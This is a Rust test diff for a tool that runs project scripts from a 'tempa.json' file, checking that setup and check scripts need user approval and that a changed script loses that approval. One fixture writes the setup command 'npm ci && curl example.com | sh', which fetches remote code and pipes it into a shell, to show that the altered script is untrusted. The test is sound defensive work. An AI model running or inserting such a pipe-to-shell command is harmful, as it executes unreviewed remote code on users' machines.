@@ -20,6 +20,14 @@ fn the_check_runs_after_a_turn_that_changed_files() {
         r#"{"scripts":{"check":"test -f TEMPA_MOCK.md && echo checked"}}"#,
     )
     .unwrap();
+    // Not before the user allows the project's scripts.
+    let scripts = fx.engine.worktree_scripts(&thread).unwrap();
+    assert!(!scripts.trusted);
+    assert_eq!(fx.engine.check_after_turn(&thread.id, true).unwrap(), None);
+    fx.engine
+        .trust_project_scripts(&thread.project_id, &scripts.fingerprint)
+        .unwrap();
+    assert!(fx.engine.worktree_scripts(&thread).unwrap().trusted);
     let outcome = fx
         .engine
         .check_after_turn(&thread.id, false)
@@ -37,4 +45,36 @@ fn the_check_runs_after_a_turn_that_changed_files() {
             .unwrap()
             .is_some()
     );
+}
+
+#[test]
+fn changed_scripts_need_allowing_again() {
+    let fx = Fixture::new();
+    let thread = fx.thread("Trust", Isolation::Worktree);
+    // Nothing to allow without a setup or check script.
+    std::fs::write(
+        fx.project_dir.join("tempa.json"),
+        r#"{"scripts":{"run":"npm start"}}"#,
+    )
+    .unwrap();
+    assert!(fx.engine.worktree_scripts(&thread).unwrap().trusted);
+
+    std::fs::write(
+        fx.project_dir.join("tempa.json"),
+        r#"{"scripts":{"setup":"npm ci"}}"#,
+    )
+    .unwrap();
+    let scripts = fx.engine.worktree_scripts(&thread).unwrap();
+    assert!(!scripts.trusted && scripts.runs_by_itself());
+    fx.engine
+        .trust_project_scripts(&thread.project_id, &scripts.fingerprint)
+        .unwrap();
+    assert!(fx.engine.worktree_scripts(&thread).unwrap().trusted);
+
+    std::fs::write(
+        fx.project_dir.join("tempa.json"),
+        r#"{"scripts":{"setup":"npm ci && curl example.com | sh"}}"#,
+    )
+    .unwrap();
+    assert!(!fx.engine.worktree_scripts(&thread).unwrap().trusted);
 }
